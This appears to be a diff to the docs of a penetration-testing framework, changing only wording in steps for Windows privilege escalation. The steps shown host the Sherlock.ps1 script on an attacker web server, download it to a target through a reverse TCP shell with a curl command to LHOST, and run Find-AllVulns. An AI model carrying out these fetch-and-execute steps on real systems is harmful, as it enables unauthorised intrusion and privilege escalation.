@@ -37,11 +37,11 @@ Most computer systems are designed for use with multiple user accounts, each of 
 
         cp venom/aux/Sherlock.ps1 /var/www/html/Sherlock.ps1
 
-   2º - Then upload the webserver using the reverse tcp shell prompt<br />
+   2º - Then upload Sherlock using the reverse tcp shell prompt<br />
 
         cmd /c curl http://LHOST/Sherlock.ps1 -o %tmp%\Sherlock.ps1
 
-   3º - Now remote execute webserver using the reverse tcp shell prompt<br />
+   3º - Now remote execute Sherlock using the reverse tcp shell prompt<br />
 
         powershell -W 1 Import-Module -Name "$Env:TMP\Sherlock.ps1" -Force;Find-AllVulns
 
